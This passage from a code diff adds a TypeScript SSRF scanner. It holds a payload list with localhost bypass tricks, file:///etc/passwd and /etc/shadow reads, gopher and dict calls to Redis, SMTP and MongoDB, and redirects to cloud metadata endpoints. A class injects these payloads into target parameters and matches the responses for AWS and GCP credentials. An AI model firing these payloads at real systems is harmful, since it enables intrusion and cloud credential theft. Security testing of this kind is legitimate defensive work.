+   819→    subcategory: 'empty-port',
+   820→    targetHost: '127.0.0.1',
+   821→    description: 'Empty port with trailing data',
+   822→    severity: 'medium',
+   823→    bypassTechnique: 'port-obfuscation',
+   824→    expectedBehavior: 'Empty port tricks parser',
+   825→    isBlind: false
+   826→  },
+   827→  {
+   828→    id: 'ssrf-bypass-007',
+   829→    payload: 'http://127.0.0.1..evil.com',
+   830→    category: 'bypass',
+   831→    subcategory: 'dot-duplication',
+   832→    targetHost: '127.0.0.1',
+   833→    description: 'Double dot DNS traversal',
+   834→    severity: 'medium',
+   835→    bypassTechnique: 'dns-traversal',
+   836→    expectedBehavior: 'DNS resolution quirks',
+   837→    isBlind: false
+   838→  },
+   839→  {
+   840→    id: 'ssrf-bypass-008',
+   841→    payload: 'https://127.0.0.1',
+   842→    category: 'bypass',
+   843→    subcategory: 'https-to-http',
+   844→    targetHost: '127.0.0.1',
+   845→    description: 'HTTPS scheme (may downgrade)',
+   846→    severity: 'high',
+   847→    bypassTechnique: 'scheme-switch',
+   848→    expectedBehavior: 'SSL verification bypass',
+   849→    isBlind: false
+   850→  },
+   851→  {
+   852→    id: 'ssrf-bypass-009',
+   853→    payload: 'http://127.0.0.1./',
+   854→    category: 'bypass',
+   855→    subcategory: 'trailing-dot',
+   856→    targetHost: '127.0.0.1',
+   857→    description: 'Trailing dot in hostname',
+   858→    severity: 'high',
+   859→    bypassTechnique: 'dns-normalization',
+   860→    expectedBehavior: 'FQDN normalization bypasses filter',
+   861→    isBlind: false,
+   862→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+   863→  },
+   864→  {
+   865→    id: 'ssrf-bypass-010',
+   866→    payload: 'http://127.0.0.1#',
+   867→    category: 'bypass',
+   868→    subcategory: 'trailing-hash',
+   869→    targetHost: '127.0.0.1',
+   870→    description: 'Trailing fragment character',
+   871→    severity: 'medium',
+   872→    bypassTechnique: 'fragment-truncation',
+   873→    expectedBehavior: 'Fragment stripped after check',
+   874→    isBlind: false
+   875→  },
+   876→  {
+   877→    id: 'ssrf-bypass-011',
+   878→    payload: 'http://127.0.0.1/',
+   879→    category: 'bypass',
+   880→    subcategory: 'trailing-slash',
+   881→    targetHost: '127.0.0.1',
+   882→    description: 'Trailing slash variation',
+   883→    severity: 'medium',
+   884→    bypassTechnique: 'path-variation',
+   885→    expectedBehavior: 'Path changes parsing behavior',
+   886→    isBlind: false
+   887→  },
+   888→  {
+   889→    id: 'ssrf-bypass-012',
+   890→    payload: 'http://127.0.0.1///',
+   891→    category: 'bypass',
+   892→    subcategory: 'multiple-slashes',
+   893→    targetHost: '127.0.0.1',
+   894→    description: 'Multiple path slashes',
+   895→    severity: 'low',
+   896→    bypassTechnique: 'path-obfuscation',
+   897→    expectedBehavior: 'Path normalization issues',
+   898→    isBlind: false
+   899→  },
+   900→  {
+   901→    id: 'ssrf-bypass-013',
+   902→    payload: 'http://\\127.0.0.1\\',
+   903→    category: 'bypass',
+   904→    subcategory: 'backslash-host',
+   905→    targetHost: '127.0.0.1',
+   906→    description: 'Backslash as separator (Windows)',
+   907→    severity: 'medium',
+   908→    bypassTechnique: 'os-specific',
+   909→    expectedBehavior: 'Windows path handling',
+   910→    isBlind: false
+   911→  },
+   912→  {
+   913→    id: 'ssrf-bypass-014',
+   914→    payload: 'http://127.0.0.1\t.evil.com',
+   915→    category: 'bypass',
+   916→    subcategory: 'tab-injection',
+   917→    targetHost: '127.0.0.1',
+   918→    description: 'Tab character in hostname',
+   919→    severity: 'high',
+   920→    bypassTechnique: 'whitespace-injection',
+   921→    expectedBehavior: 'Tab truncates hostname',
+   922→    isBlind: false
+   923→  },
+   924→  {
+   925→    id: 'ssrf-bypass-015',
+   926→    payload: 'http://127.0.0.1\n.evil.com',
+   927→    category: 'bypass',
+   928→    subcategory: 'newline-injection',
+   929→    targetHost: '127.0.0.1',
+   930→    description: 'Newline in hostname (HTTP header split)',
+   931→    severity: 'critical',
+   932→    bypassTechnique: 'header-injection',
+   933→    expectedBehavior: 'CR/LF breaks HTTP parsing',
+   934→    isBlind: false
+   935→  },
+   936→  {
+   937→    id: 'ssrf-bypass-016',
+   938→    payload: 'http://0x7f0:1',
+   939→    category: 'bypass',
+   940→    subcategory: 'shorthand-ipv6',
+   941→    targetHost: '127.0.0.1',
+   942→    description: 'IPv6 shorthand that resolves to 127.0.0.1',
+   943→    severity: 'high',
+   944→    bypassTechnique: 'ipv6-mapping',
+   945→    expectedBehavior: 'IPv4-mapped IPv6 address',
+   946→    isBlind: false
+   947→  },
+   948→
+   949→  // ==========================================================================
+   950→  // PROTOCOL SMUGGLING
+   951→  // ==========================================================================
+   952→  {
+   953→    id: 'ssrf-proto-001',
+   954→    payload: 'file:///etc/passwd',
+   955→    category: 'protocol-smuggling',
+   956→    subcategory: 'file-protocol',
+   957→    targetHost: '',
+   958→    description: 'File protocol - read local files',
+   959→    severity: 'critical',
+   960→    bypassTechnique: 'protocol-change',
+   961→    expectedBehavior: 'Read arbitrary local files',
+   962→    isBlind: false,
+   963→    contentIndicators: [
+   964→      /root:.*:0:0:/, /\/bin\/bash/, /\/bin\/sh/,
+   965→      /daemon:.*:/, /nobody:.*:/
+   966→    ]
+   967→  },
+   968→  {
+   969→    id: 'ssrf-proto-002',
+   970→    payload: 'file:///etc/hosts',
+   971→    category: 'protocol-smuggling',
+   972→    subcategory: 'file-protocol',
+   973→    targetHost: '',
+   974→    description: 'File protocol - hosts file',
+   975→    severity: 'high',
+   976→    bypassTechnique: 'protocol-change',
+   977→    expectedBehavior: 'Read system hosts file',
+   978→    isBlind: false,
+   979→    contentIndicators: [/localhost/i, /127\.0\.0\.1/i, /nameserver/i]
+   980→  },
+   981→  {
+   982→    id: 'ssrf-proto-003',
+   983→    payload: 'file:///etc/shadow',
+   984→    category: 'protocol-smuggling',
+   985→    subcategory: 'file-protocol-shadow',
+   986→    targetHost: '',
+   987→    description: 'File protocol - shadow file (root required)',
+   988→    severity: 'critical',
+   989→    bypassTechnique: 'protocol-change',
+   990→    expectedBehavior: 'Read password hashes',
+   991→    isBlind: false,
+   992→    contentIndicators: [/root:.*:/, /\$[156]\$[a-zA-Z0-9\$\.\/]+/]
+   993→  },
+   994→  {
+   995→    id: 'ssrf-proto-004',
+   996→    payload: 'dict://127.0.0.1:6379/INFO',
+   997→    category: 'protocol-smuggling',
+   998→    subcategory: 'dict-redis',
+   999→    targetHost: '127.0.0.1',
+  1000→    targetPort: 6379,
+  1001→    description: 'Dict protocol - Redis INFO command',
+  1002→    severity: 'critical',
+  1003→    bypassTechnique: 'protocol-change',
+  1004→    expectedBehavior: 'Extract Redis info via dict://',
+  1005→    isBlind: false,
+  1006→    contentIndicators: [/redis_version/i, /used_memory/i, /connected_clients/i, /total_commands_processed/i]
+  1007→  },
+  1008→  {
+  1009→    id: 'ssrf-proto-005',
+  1010→    payload: 'gopher://127.0.0.1:6379/_INFO',
+  1011→    category: 'protocol-smuggling',
+  1012→    subcategory: 'gopher-redis',
+  1013→    targetHost: '127.0.0.1',
+  1014→    targetPort: 6379,
+  1015→    description: 'Gopher protocol - Redis command injection',
+  1016→    severity: 'critical',
+  1017→    bypassTechnique: 'protocol-change',
+  1018→    expectedBehavior: 'Send raw Redis commands via gopher',
+  1019→    isBlind: false,
+  1020→    contentIndicators: [/redis_version/i, /# Server/i, /# Clients/i]
+  1021→  },
+  1022→  {
+  1023→    id: 'ssrf-proto-006',
+  1024→    payload: 'gopher://127.0.0.1:25/_HELO%20test',
+  1025→    category: 'protocol-smuggling',
+  1026→    subcategory: 'gopher-smtp',
+  1027→    targetHost: '127.0.0.1',
+  1028→    targetPort: 25,
+  1029→    description: 'Gopher protocol - SMTP interaction',
+  1030→    severity: 'high',
+  1031→    bypassTechnique: 'protocol-change',
+  1032→    expectedBehavior: 'SMTP server fingerprinting',
+  1033→    isBlind: false,
+  1034→    contentIndicators: [/220/i, /SMTP/i, /ESMTP/i, /Postfix/i, /Sendmail/i]
+  1035→  },
+  1036→  {
+  1037→    id: 'ssrf-proto-007',
+  1038→    payload: 'gopher://127.0.0.1:27017/_',
+  1039→    category: 'protocol-smuggling',
+  1040→    subcategory: 'gopher-mongodb',
+  1041→    targetHost: '127.0.0.1',
+  1042→    targetPort: 27017,
+  1043→    description: 'Gopher protocol - MongoDB probe',
+  1044→    severity: 'high',
+  1045→    bypassTechnique: 'protocol-change',
+  1046→    expectedBehavior: 'MongoDB raw socket access',
+  1047→    isBlind: true,
+  1048→    expectedDelayMs: 2000
+  1049→  },
+  1050→  {
+  1051→    id: 'ssrf-proto-008',
+  1052→    payload: 'ftp://127.0.0.1:21/',
+  1053→    category: 'protocol-smuggling',
+  1054→    subcategory: 'ftp-protocol',
+  1055→    targetHost: '127.0.0.1',
+  1056→    targetPort: 21,
+  1057→    description: 'FTP protocol - anonymous login attempt',
+  1058→    severity: 'medium',
+  1059→    bypassTechnique: 'protocol-change',
+  1060→    expectedBehavior: 'FTP service enumeration',
+  1061→    isBlind: false,
+  1062→    contentIndicators: [/220/i, /FTP/i, /vsftpd/i, /FileZilla/i, /ready/i]
+  1063→  },
+  1064→
+  1065→  // ==========================================================================
+  1066→  // REDIRECT-BASED SSRF
+  1067→  // ==========================================================================
+  1068→  {
+  1069→    id: 'ssrf-redir-001',
+  1070→    payload: 'https://example.com/redirect?url=http://127.0.0.1',
+  1071→    category: 'redirect',
+  1072→    subcategory: 'open-redirect-chain',
+  1073→    targetHost: '127.0.0.1',
+  1074→    description: 'Open redirect chain to localhost',
+  1075→    severity: 'high',
+  1076→    bypassTechnique: 'redirect-chain',
+  1077→    expectedBehavior: 'Server follows redirect to internal',
+  1078→    isBlind: false,
+  1079→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  1080→  },
+  1081→  {
+  1082→    id: 'ssrf-redir-002',
+  1083→    payload: 'https://example.com/redirect?url=http://169.254.169.254/latest/meta-data/',
+  1084→    category: 'redirect',
+  1085→    subcategory: 'open-redirect-aws',
+  1086→    targetHost: '169.254.169.254',
+  1087→    description: 'Open redirect chain to AWS metadata',
+  1088→    severity: 'critical',
+  1089→    bypassTechnique: 'redirect-chain',
+  1090→    expectedBehavior: 'Cloud metadata via redirect',
+  1091→    isBlind: false,
+  1092→    contentIndicators: [/ami-/i, /instance-id/i, /iam/i]
+  1093→  },
+  1094→  {
+  1095→    id: 'ssrf-redir-003',
+  1096→    payload: 'https://tinyurl.com/ytest',  // Example placeholder
+  1097→    category: 'redirect',
+  1098→    subcategory: 'url-shortener',
+  1099→    targetHost: '',
+  1100→    description: 'URL shortener redirect (test if followed)',
+  1101→    severity: 'medium',
+  1102→    bypassTechnique: 'url-shortener',
+  1103→    expectedBehavior: 'Shortener redirects to internal',
+  1104→    isBlind: false
+  1105→  },
+  1106→  {
+  1107→    id: 'ssrf-redir-004',
+  1108→    payload: 'https://bit.ly/test123',  // Example placeholder
+  1109→    category: 'redirect',
+  1110→    subcategory: 'url-shortener-bitly',
+  1111→    targetHost: '',
+  1112→    description: 'Bit.ly shortener redirect',
+  1113→    severity: 'medium',
+  1114→    bypassTechnique: 'url-shortener',
+  1115→    expectedBehavior: 'Bit.ly redirect following',
+  1116→    isBlind: false
+  1117→  },
+  1118→
+  1119→  // ==========================================================================
+  1120→  // DNS REBINDING INDICATORS
+  1121→  // ==========================================================================
+  1122→  {
+  1123→    id: 'ssrf-dns-001',
+  1124→    payload: 'http://127.0.0.1.nip.io',
+  1125→    category: 'dns-rebinding',
+  1126→    subcategory: 'nip-io',
+  1127→    targetHost: '127.0.0.1',
+  1128→    description: 'nip.io wildcard DNS to 127.0.0.1',
+  1129→    severity: 'high',
+  1130→    bypassTechnique: 'dns-wildcard',
+  1131→    expectedBehavior: 'Wildcard DNS resolves to internal',
+  1132→    isBlind: false,
+  1133→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  1134→  },
+  1135→  {
+  1136→    id: 'ssrf-dns-002',
+  1137→    payload: 'http://localhost.sslip.io',
+  1138→    category: 'dns-rebinding',
+  1139→    subcategory: 'sslip-io',
+  1140→    targetHost: '127.0.0.1',
+  1141→    description: 'sslip.io resolves to IP in name',
+  1142→    severity: 'high',
+  1143→    bypassTechnique: 'dns-wildcard',
+  1144→    expectedBehavior: 'IP-as-subdomain bypass',
+  1145→    isBlind: false,
+  1146→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  1147→  },
+  1148→  {
+  1149→    id: 'ssrf-dns-003',
+  1150→    payload: 'http://169254169254.readthedocs.io',
+  1151→    category: 'dns-rebinding',
+  1152→    subcategory: 'readthedocs',
+  1153→    targetHost: '169.254.169.254',
+  1154→    description: 'readthedocs.io IP subdomain',
+  1155→    severity: 'high',
+  1156→    bypassTechnique: 'dns-wildcard',
+  1157→    expectedBehavior: 'Cloud metadata IP via subdomain',
+  1158→    isBlind: false,
+  1159→    contentIndicators: [/169\.254\.169\.254/i, /meta-data/i]
+  1160→  },
+  1161→  {
+  1162→    id: 'ssrf-dns-004',
+  1163→    payload: 'http://localdev.me',
+  1164→    category: 'dns-rebinding',
+  1165→    subcategory: 'localdev-me',
+  1166→    targetHost: '127.0.0.1',
+  1167→    description: 'localdev.me always resolves to 127.0.0.1',
+  1168→    severity: 'high',
+  1169→    bypassTechnique: 'dns-reserved',
+  1170→    expectedBehavior: 'Reserved TLD for development',
+  1171→    isBlind: false,
+  1172→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  1173→  },
+  1174→  {
+  1175→    id: 'ssrf-dns-005',
+  1176→    payload: 'http://vcap.me',
+  1177→    category: 'dns-rebinding',
+  1178→    subcategory: 'vcap-me',
+  1179→    targetHost: '127.0.0.1',
+  1180→    description: 'vcap.me resolves to 127.0.0.1',
+  1181→    severity: 'high',
+  1182→    bypassTechnique: 'dns-reserved',
+  1183→    expectedBehavior: 'Cloud Foundry test domain',
+  1184→    isBlind: false,
+  1185→    contentIndicators: [/127\.0\.0\.1/i, /localhost/i]
+  1186→  },
+  1187→
+  1188→  // ==========================================================================
+  1189→  // HEADER-BASED SSRF (X-Forwarded-For, etc.)
+  1190→  // ==========================================================================
+  1191→  {
+  1192→    id: 'ssrf-header-001',
+  1193→    payload: 'http://127.0.0.1',
+  1194→    category: 'header-based',
+  1195→    subcategory: 'url-header',
+  1196→    targetHost: '127.0.0.1',
+  1197→    description: 'URL parameter with header manipulation',
+  1198→    severity: 'high',
+  1199→    bypassTechnique: 'header-manipulation',
+  1200→    expectedBehavior: 'Backend trusts forwarded header',
+  1201→    isBlind: false
+  1202→  }
+  1203→];
+  1204→
+  1205→// ============================================================================
+  1206→// SSRF Scanner Class - Production Implementation
+  1207→// ============================================================================
+  1208→
+  1209→class SSRFScanner {
+  1210→  private timeout: number = 15000;
+  1211→  private delayThreshold: number = 5000;
+  1212→
+  1213→  constructor() {
+  1214→    console.log(`[SSRF Scanner] Initialized with ${SSRF_PAYLOADS.length} payloads`);
+  1215→  }
+  1216→
+  1217→  /**
+  1218→   * Establish baseline response from target
+  1219→   * Critical for timing-based detection
+  1220→   */
+  1221→  private async establishBaseline(
+  1222→    targetUrl: string,
+  1223→    method: string = 'GET',
+  1224→    customHeaders?: Record<string, string>
+  1225→  ): Promise<BaselineResult> {
+  1226→    const startTime = Date.now();
+  1227→    
+  1228→    try {
+  1229→      const controller = new AbortController();
+  1230→      const timeoutId = setTimeout(() => controller.abort(), this.timeout);
+  1231→      
+  1232→      const headers: Record<string, string> = {
+  1233→        'Accept': '*/*',
+  1234→        'User-Agent': 'SecurityAudit/1.0 SSRF-Baseline',
+  1235→        ...customHeaders
+  1236→      };
+  1237→
+  1238→      const response = await fetch(targetUrl, {
+  1239→        method,
+  1240→        headers,
+  1241→        signal: controller.signal,
+  1242→        redirect: 'follow'
+  1243→      });
+  1244→
+  1245→      const body = await response.text();
+  1246→      const responseTime = Date.now() - startTime;
+  1247→      clearTimeout(timeoutId);
+  1248→
+  1249→      return {
+  1250→        statusCode: response.status,
+  1251→        responseTimeMs: responseTime,
+  1252→        bodyLength: body.length,
+  1253→        bodyHash: this.simpleHash(body),
+  1254→        headers: Object.fromEntries(response.headers.entries())
+  1255→      };
+  1256→    } catch (error) {
+  1257→      return {
+  1258→        statusCode: 0,
+  1259→        responseTimeMs: Date.now() - startTime,
+  1260→        bodyLength: 0,
+  1261→        bodyHash: 'error',
+  1262→        headers: {}
+  1263→      };
+  1264→    }
+  1265→  }
+  1266→
+  1267→  /**
+  1268→   * Simple hash function for body comparison
+  1269→   */
+  1270→  private simpleHash(str: string): string {
+  1271→    let hash = 0;
+  1272→    for (let i = 0; i < Math.min(str.length, 1000); i++) {
+  1273→      const char = str.charCodeAt(i);
+  1274→      hash = ((hash << 5) - hash) + char;
+  1275→      hash = hash & hash;
+  1276→    }
+  1277→    return hash.toString(16);
+  1278→  }
+  1279→
+  1280→  /**
+  1281→   * Execute single SSRF test with real HTTP request
+  1282→   */
+  1283→  private async executeSSRFTest(
+  1284→    targetUrl: string,
+  1285→    paramName: string,
+  1286→    paramValue: string,
+  1287→    payload: SsrfTestPayload,
+  1288→    method: string = 'GET',
+  1289→    customHeaders?: Record<string, string>,
+  1290→    baseline?: BaselineResult
+  1291→  ): Promise<SSRFTestResult> {
+  1292→    const testStartTime = Date.now();
+  1293→    
+  1294→    try {
+  1295→      // Construct test URL with payload injected
+  1296→      const url = new URL(targetUrl);
+  1297→      
+  1298→      // For header-based tests, we modify headers instead of params
+  1299→      if (payload.category === 'header-based') {
+  1300→        // Will be handled separately
+  1301→      } else {
+  1302→        // Inject payload into parameter
+  1303→        url.searchParams.set(paramName, payload.payload);
+  1304→      }
+  1305→
+  1306→      const testUrl = url.toString();
+  1307→      const controller = new AbortController();
+  1308→      
+  1309→      // Set timeout based on whether this is a blind test
+  1310→      const testTimeout = payload.isBlind 
+  1311→        ? (payload.expectedDelayMs || 5000) + 5000 
+  1312→        : this.timeout;
+  1313→      
+  1314→      const timeoutId = setTimeout(() => controller.abort(), testTimeout);
+  1315→
+  1316→      const headers: Record<string, string> = {
+  1317→        'Accept': '*/*',
+  1318→        'User-Agent': 'SecurityAudit/1.0 SSRF-Test',
+  1319→        ...customHeaders
+  1320→      };
+  1321→
+  1322→      // Add SSRF-related headers for header-based tests
+  1323→      if (payload.category === 'header-based') {
+  1324→        headers['X-Forwarded-Host'] = '127.0.0.1';
+  1325→        headers['X-Forwarded-For'] = '127.0.0.1';
+  1326→        headers['X-Original-URL'] = payload.payload;
+  1327→        headers['X-Rewrite-URL'] = payload.payload;
+  1328→      }
+  1329→
+  1330→      const response = await fetch(testUrl, {
+  1331→        method,
+  1332→        headers,
+  1333→        signal: controller.signal,
+  1334→        redirect: 'manual' // Don't auto-follow redirects - we want to see them
+  1335→      });
+  1336→
+  1337→      const body = await response.text();
+  1338→      const responseTime = Date.now() - testStartTime;
+  1339→      clearTimeout(timeoutId);
+  1340→
+  1341→      // Get redirect location if present
+  1342→      const redirectUrl = response.headers.get('location') || undefined;
+  1343→
+  1344→      const result: SSRFTestResult = {
+  1345→        payloadId: payload.id,
+  1346→        payload: payload.payload,
+  1347→        url: testUrl,
+  1348→        statusCode: response.status,
+  1349→        responseTimeMs: responseTime,
+  1350→        bodyLength: body.length,
+  1351→        bodySnippet: body.substring(0, 1000),
+  1352→        headers: Object.fromEntries(response.headers.entries()),
+  1353→        redirectUrl,
+  1354→        isVulnerable: false,
+  1355→        confidence: 0,
+  1356→        evidence: '',
+  1357→        detectionMethod: 'content'
+  1358→      };
+  1359→
+  1360→      // Run detection analysis
+  1361→      const detection = this.analyzeSSRFResponse(result, payload, baseline);
+  1362→      
+  1363→      return {
+  1364→        ...result,
+  1365→        ...detection
+  1366→      };
+  1367→
+  1368→    } catch (error) {
+  1369→      const responseTime = Date.now() - testStartTime;
+  1370→      const errorMessage = error instanceof Error ? error.message : 'Unknown error';
+  1371→      
+  1372→      // Error itself can be an indicator (connection refused = port exists but closed)
+  1373→      const result: SSRFTestResult = {
+  1374→        payloadId: payload.id,
+  1375→        payload: payload.payload,
+  1376→        url: targetUrl,
+  1377→        statusCode: 0,
+  1378→        responseTimeMs: responseTime,
+  1379→        bodyLength: 0,
+  1380→        bodySnippet: '',
+  1381→        headers: {},
+  1382→        error: errorMessage,
+  1383→        isVulnerable: false,
+  1384→        confidence: 0,
+  1385→        evidence: '',
+  1386→        detectionMethod: 'error-message'
+  1387→      };
+  1388→
+  1389→      // Analyze error for vulnerability indicators
+  1390→      const errorDetection = this.analyzeErrorForSSRF(error, payload, responseTime, baseline);
+  1391→      
+  1392→      return {
+  1393→        ...result,
+  1394→        ...errorDetection
+  1395→      };
+  1396→    }
+  1397→  }
+  1398→
+  1399→  /**
+  1400→   * Analyze response for SSRF vulnerability indicators
+  1401→   */
+  1402→  private analyzeSSRFResponse(
+  1403→    result: SSRFTestResult,
+  1404→    payload: SsrfTestPayload,
+  1405→    baseline?: BaselineResult
+  1406→  ): { isVulnerable: boolean; confidence: number; evidence: string; detectionMethod: SSRFTestResult['detectionMethod'] } {
+  1407→    
+  1408→    const body = result.bodySnippet;
+  1409→    
+  1410→    // ========================================================================
+  1411→    // 1. CLOUD METADATA DETECTION (Highest Priority)
+  1412→    // ========================================================================
+  1413→    if (payload.category === 'cloud-metadata') {
+  1414→      const cloudDetection = this.detectCloudMetadata(body, payload);
+  1415→      if (cloudDetection.detected) {
+  1416→        return {
+  1417→          isVulnerable: true,
+  1418→          confidence: cloudDetection.confidence,
+  1419→          evidence: cloudDetection.evidence,
+  1420→          detectionMethod: 'content'
+  1421→        };
+  1422→      }
+  1423→    }
+  1424→
+  1425→    // ========================================================================
+  1426→    // 2. FILE CONTENT DETECTION (Protocol Smuggling)
+  1427→    // ========================================================================
+  1428→    if (payload.category === 'protocol-smuggling' && payload.subcategory.includes('file')) {
+  1429→      const fileDetection = this.detectFileContent(body);
+  1430→      if (fileDetection.detected) {
+  1431→        return {
+  1432→          isVulnerable: true,
+  1433→          confidence: fileDetection.confidence,
+  1434→          evidence: fileDetection.evidence,
+  1435→          detectionMethod: 'content'
+  1436→        };
+  1437→      }
+  1438→    }
+  1439→
+  1440→    // ========================================================================
+  1441→    // 3. SERVICE FINGERPRINT DETECTION
+  1442→    // ========================================================================
+  1443→    if (payload.category === 'internal-services') {
+  1444→      const serviceDetection = this.detectServiceFingerprint(body, payload.targetPort);
+  1445→      if (serviceDetection.detected) {
+  1446→        return {
+  1447→          isVulnerable: true,
+  1448→          confidence: serviceDetection.confidence,
+  1449→          evidence: serviceDetection.evidence,
+  1450→          detectionMethod: 'content'
+  1451→        };
+  1452→      }
+  1453→    }
+  1454→
+  1455→    // ========================================================================
+  1456→    // 4. REDIRECT DETECTION
+  1457→    // ========================================================================
+  1458→    if ([301, 302, 303, 307, 308].includes(result.statusCode)) {
+  1459→      const redirectDetection = this.detectMaliciousRedirect(result.redirectUrl || '');
+  1460→      if (redirectDetection.detected) {
+  1461→        return {
+  1462→          isVulnerable: true,
+  1463→          confidence: redirectDetection.confidence,
+  1464→          evidence: redirectDetection.evidence,
+  1465→          detectionMethod: 'redirect'
+  1466→        };
+  1467→      }
+  1468→    }
+  1469→
+  1470→    // ========================================================================
+  1471→    // 5. TIMING-BASED BLIND DETECTION
+  1472→    // ========================================================================
+  1473→    if (payload.isBlind && baseline) {
+  1474→      const timeDiff = result.responseTimeMs - baseline.responseTimeMs;
+  1475→      const expectedDelay = payload.expectedDelayMs || 5000;
+  1476→      
+  1477→      // If response took significantly longer than baseline
+  1478→      if (timeDiff > expectedDelay * 0.5) {
+  1479→        return {
+  1480→          isVulnerable: true,
+  1481→          confidence: Math.min(0.85, (timeDiff / expectedDelay) * 0.7),
+  1482→          evidence: `Timing anomaly: ${result.responseTimeMs}ms vs ${baseline.responseTimeMs}ms baseline (+${timeDiff}ms)`,
+  1483→          detectionMethod: 'timing'
+  1484→        };
+  1485→      }
+  1486→      
+  1487→      // Fast response might indicate successful internal connection
+  1488→      if (result.responseTimeMs < 200 && result.statusCode !== 404 && result.statusCode !== 503) {
+  1489→        return {
+  1490→          isVulnerable: true,
+  1491→          confidence: 0.55,
+  1492→          evidence: `Fast response (${result.responseTimeMs}ms) suggests local/internal connection`,
+  1493→          detectionMethod: 'timing'
+  1494→        };
+  1495→      }
+  1496→    }
+  1497→
+  1498→    // Also check timing without baseline for obvious delays
+  1499→    if (payload.isBlind && !baseline && result.responseTimeMs > (payload.expectedDelayMs || 5000) * 0.7) {
+  1500→      return {
+  1501→        isVulnerable: true,
+  1502→        confidence: 0.65,
+  1503→        evidence: `Slow response (${result.responseTimeMs}ms) indicates possible internal connection attempt`,
+  1504→        detectionMethod: 'timing'
+  1505→      };
+  1506→    }
+  1507→
+  1508→    // ========================================================================
+  1509→    // 6. CONTENT INDICATOR MATCHING
+  1510→    // ========================================================================
+  1511→    if (payload.contentIndicators && payload.contentIndicators.length > 0) {
+  1512→      for (const pattern of payload.contentIndicators) {
+  1513→        if (pattern.test(body)) {
+  1514→          const match = body.match(pattern)?.[0]?.substring(0, 100) || '';
+  1515→          return {
+  1516→            isVulnerable: true,
+  1517→            confidence: 0.88,
+  1518→            evidence: `Content pattern matched: ${match}`,
+  1519→            detectionMethod: 'content'
+  1520→          };
+  1521→        }
+  1522→      }
+  1523→    }
+  1524→
+  1525→    // ========================================================================
+  1526→    // 7. STATUS CODE ANALYSIS
+  1527→    // ========================================================================
+  1528→    if (result.statusCode === 200 && body.length > 100) {
+  1529→      // Successful response to sensitive target
+  1530→      const hasContent = body.toLowerCase().includes('error') === false;
+  1531→      const hasInternalContent = this.hasInternalContent(body);
+  1532→      
+  1533→      if (hasContent && hasInternalContent) {
+  1534→        return {
+  1535→          isVulnerable: true,
+  1536→          confidence: 0.72,
+  1537→          evidence: `Successful 200 OK with ${body.length} bytes containing internal indicators`,
+  1538→          detectionMethod: 'status'
+  1539→        };
+  1540→      }
+  1541→      
+  1542→      if (hasContent && payload.severity === 'critical') {
+  1543→        return {
+  1544→          isVulnerable: true,
+  1545→          confidence: 0.58,
+  1546→          evidence: `Successful response (${body.length} bytes) to critical target`,
+  1547→          detectionMethod: 'status'
+  1548→        };
+  1549→      }
+  1550→    }
+  1551→
+  1552→    // Connection refused (port exists but service not listening) can indicate internal reachability
+  1553→    if (result.bodySnippet.includes('Connection refused') || 
+  1554→        result.bodySnippet.includes('ECONNREFUSED')) {
+  1555→      return {
+  1556→        isVulnerable: true,
+  1557→        confidence: 0.62,
+  1558→        evidence: 'Connection refused indicates internal network reachability',
+  1559→        detectionMethod: 'error-message'
+  1560→      };
+  1561→    }
+  1562→
+  1563→    return { isVulnerable: false, confidence: 0, evidence: '', detectionMethod: 'content' };
+  1564→  }
+  1565→
+  1566→  /**
+  1567→   * Detect cloud metadata in response body
+  1568→   */
+  1569→  private detectCloudMetadata(
+  1570→    body: string,
+  1571→    payload: SsrfTestPayload
+  1572→  ): { detected: boolean; confidence: number; evidence: string } {
+  1573→    
+  1574→    // AWS Metadata Patterns
+  1575→    const awsPatterns = [
+  1576→      { pattern: /ami-[a-f0-9]+/i, desc: 'AMI ID' },
+  1577→      { pattern: /i-[a-f0-9]{8,}/i, desc: 'Instance ID' },
+  1578→      { pattern: /AIDAPFN[A-Z0-9]*/i, desc: 'AWS Profile' },
+  1579→      { pattern: /ASIA[A-Z0-9]{16}/i, desc: 'AWS Access Key' },
+  1580→      { pattern: /"availabilityZone"\s*:\s*"[^"]+"/i, desc: 'Availability Zone' },
+  1581→      { pattern: /"instanceId"\s*:\s*"[^"]+"/i, desc: 'Instance ID field' },
+  1582→      { pattern: /"privateIp"\s*:\s*"[^"]+"/i, desc: 'Private IP field' },
+  1583→      { pattern: /"region"\s*:\s*"[^"]+"/i, desc: 'Region field' },
+  1584→      { pattern: /"code"\s*:\s*"Success"/i, desc: 'Success code' },
+  1585→      { pattern: /"lastUpdated"\s*:\s*"[^"]+"/i, desc: 'Last updated' },
+  1586→      { pattern: /"type"\s*:\s*"AWS-HMAC"/i, desc: 'HMAC type' },
+  1587→      { pattern: /"accessKeyId"\s*:\s*"ASI[A-Z0-9]+"/i, desc: 'Access Key ID' },
+  1588→      { pattern: /"secretAccessKey"\s*:\s*"[^"]{20,}"/i, desc: 'Secret Access Key' },
+  1589→      { pattern: /"token"\s*:\s*"FQo[^"]+/i, desc: 'Session Token' },
+  1590→    ];
+  1591→
+  1592→    for (const ap of awsPatterns) {
+  1593→      if (ap.pattern.test(body)) {
+  1594→        return {
+  1595→          detected: true,
+  1596→          confidence: 0.97,
+  1597→          evidence: `AWS Metadata: ${ap.desc} detected - ${body.match(ap.pattern)?.[0]?.substring(0, 60)}`
+  1598→        };
+  1599→      }
+  1600→    }
+  1601→
+  1602→    // GCP Metadata Patterns
+  1603→    const gcpPatterns = [
+  1604→      { pattern: /projects\/\d+(?:-[\w]+)?/i, desc: 'Project ID/Number' },
+  1605→      { pattern: /"scopes"\s*:\s*\[[^\]]+\]/i, desc: 'OAuth Scopes' },
+  1606→      { pattern: /"email"\s*:\s*"[^"]*@[^"]+\.gserviceaccount\.com"/i, desc: 'Service Account Email' },
+  1607→      { pattern: /ya29\.[a-zA-Z0-9_-]+/i, desc: 'OAuth2 Token' },
+  1608→      { pattern: /"access_token"\s*:\s*"ya29/i, desc: 'Access Token Field' },
+  1609→      { pattern: /"expires_in"\s*:\s*\d+/i, desc: 'Token Expiry' },
+  1610→      { pattern: /"token_type"\s*:\s*"Bearer"/i, desc: 'Token Type' },
+  1611→    ];
+  1612→
+  1613→    for (const gp of gcpPatterns) {
+  1614→      if (gp.pattern.test(body)) {
+  1615→        return {
+  1616→          detected: true,
+  1617→          confidence: 0.95,
+  1618→          evidence: `GCP Metadata: ${gp.desc} detected`
+  1619→        };
+  1620→      }
